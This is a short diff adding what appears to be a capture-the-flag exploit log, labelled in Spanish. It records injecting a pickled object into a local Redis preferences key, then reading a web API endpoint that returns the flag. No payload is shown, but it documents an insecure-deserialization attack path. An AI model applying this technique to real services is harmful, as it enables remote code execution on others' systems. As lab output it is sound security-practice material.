@@ -1,0 +1,5 @@
+[*] SET prefs:caza@flag.local = pickle(75 bytes) via Redis 127.0.0.1:6379 -> +OK
+[*] GET http://127.0.0.1:5001/api/preferences/caza@flag.local
+[*] respuesta: "FLAG{compromiso_web}\n"
+
+[+] F1 CAZADA: FLAG{compromiso_web}\n
